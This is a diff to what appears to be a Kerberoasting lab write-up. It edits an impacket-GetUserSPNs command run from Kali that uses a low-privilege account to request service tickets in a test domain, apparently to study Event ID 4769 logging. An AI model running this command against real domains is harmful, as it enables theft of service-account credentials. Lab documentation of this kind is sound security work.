@@ -21,7 +21,7 @@ This is required for Windows to log Event ID 4769.
 Run from Kali, using any valid low-privilege domain account (user01) to enumerate and request a ticket for the SPN:
 
 ```
-impacket-GetUserSPNs -dc-ip 192.168.255.10 lab.local/user01:'<password>' -request
+impacket-GetUserSPNs -dc-ip 192.168.255.10 lab.local/user01:<password> -request
 ```
 
 ## Issue encountered: RC4 ticket refused (KDC_ERR_ETYPE_NOSUPP)
